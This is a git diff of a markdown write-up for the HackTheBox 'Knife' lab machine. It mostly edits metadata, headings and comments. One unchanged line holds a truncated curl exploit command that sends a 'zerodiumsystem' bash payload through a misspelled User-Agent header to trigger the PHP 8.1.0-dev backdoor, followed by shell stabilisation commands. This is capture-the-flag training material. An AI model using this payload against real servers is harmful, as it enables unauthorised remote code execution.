@@ -1,9 +1,18 @@
-﻿---
+---
 description: >-
-  Knife HackTheBox Easy Linux machine writeup covering PHP 8.1.0-dev -
-  'User-Agent' remote code execution [RCE] and abusing Sudoers Privilege (Knife
-  Binary) [privilege escalation], with practical comman
+  Knife HackTheBox Easy Linux machine writeup covering PHP 8.1.0-dev - 'User-Agent' Remote
+  Code Execution (RCE), Abusing Sudoers Privilege (Knife Binary) (Privilege Escalation), with
+  practical enumeration, exploitation, foothold, and privilege escalation notes.
 icon: linux
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - linux
+  - easy
+  - knife
+  - penetration-testing
+  - privilege-escalation
 layout:
   width: default
   title:
@@ -19,7 +28,7 @@ layout:
   metadata:
     visible: true
   tags:
-    visible: true
+    visible: false
   actions:
     visible: true
 ---
@@ -31,11 +40,11 @@ layout:
 {% hint style="warning" %}
 Skills:
 
-* PHP 8.1.0-dev - 'User-Agent' Remote Code Execution /[RCE]
-* Abusing Sudoers Privilege (Knife Binary) /[Privilege Escalation]
+* PHP 8.1.0-dev - 'User-Agent' Remote Code Execution (RCE)
+* Abusing Sudoers Privilege (Knife Binary) (Privilege Escalation)
 {% endhint %}
 
-## Recognition
+## Reconnaissance
 
 **Workspace Setup:**
 
@@ -127,7 +136,7 @@ curl -s -X GET http://10.10.10.242 -H "User-Agentt: zerodiumsystem('bash -c /"ba
 
 ```bash
 script /dev/null -c bash
-#contrôle Z
+# Ctrl+Z
 
 stty raw -echo; fg
 reset xterm
